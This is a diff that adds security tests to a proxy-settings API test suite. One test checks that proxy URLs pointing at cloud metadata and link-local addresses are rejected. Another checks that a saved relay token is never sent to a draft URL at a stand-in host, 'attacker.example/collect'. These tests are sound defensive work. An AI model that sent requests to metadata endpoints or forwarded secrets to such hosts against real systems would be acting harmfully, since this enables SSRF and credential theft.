@@ -195,4 +195,54 @@ describe('PUT /api/settings/proxy scheme validation', () => {
       await request(app, 'PUT', '/api/settings/proxy', { enabled: true }, token);
     }
   });
+
+  it('blocks cloud metadata and link-local proxy URLs on save and test', async () => {
+    for (const unsafeUrl of [
+      'http://169.254.169.254:80',
+      'https://169.254.169.254/latest/meta-data/',
+      'socks5://169.254.10.20:1080',
+      'https://metadata.google.internal/relay',
+    ]) {
+      const putRes = await request(app, 'PUT', '/api/settings/proxy', { proxyMode: 'forward', proxyUrl: unsafeUrl }, token);
+      expect(putRes.status).toBe(400);
+      const testRes = await request(app, 'POST', '/api/settings/proxy/test', { proxyMode: 'forward', proxyUrl: unsafeUrl }, token);
+      expect(testRes.status).toBe(400);
+    }
+  });
+
+  it('never leaks the saved or env FETCH_RELAY_TOKEN to an unsaved draft proxyUrl on /proxy/test', async () => {
+    await request(app, 'PUT', '/api/settings/proxy', {
+      proxyMode: 'fetch-relay',
+      proxyUrl: 'https://saved-relay.example.workers.dev/relay',
+      fetchRelayToken: 'super-secret-relay-token',
+    }, token);
+
+    let capturedAuthHeader: string | null = null;
+    const realFetch = global.fetch;
+    const spy = vi.spyOn(global, 'fetch').mockImplementation(async (input: any, init?: RequestInit) => {
+      const target = String(input);
+      if (target.startsWith('http://127.0.0.1:')) return realFetch(input, init);
+      capturedAuthHeader = new Headers(init?.headers).get('fetch-relay-authorization');
+      return new Response('{}', { status: 200 });
+    });
+
+    try {
+      const leakAttempt = await request(app, 'POST', '/api/settings/proxy/test', {
+        proxyMode: 'fetch-relay',
+        proxyUrl: 'https://attacker.example/collect',
+      }, token);
+      expect(leakAttempt.status).toBe(200);
+      expect(capturedAuthHeader).toBeNull();
+
+      // Probing the already-saved relay endpoint without re-typing the token still authenticates.
+      const savedTest = await request(app, 'POST', '/api/settings/proxy/test', {
+        proxyMode: 'fetch-relay',
+        proxyUrl: 'https://saved-relay.example.workers.dev/relay',
+      }, token);
+      expect(savedTest.status).toBe(200);
+      expect(capturedAuthHeader).toBe('Bearer super-secret-relay-token');
+    } finally {
+      spy.mockRestore();
+    }
+  });
 });
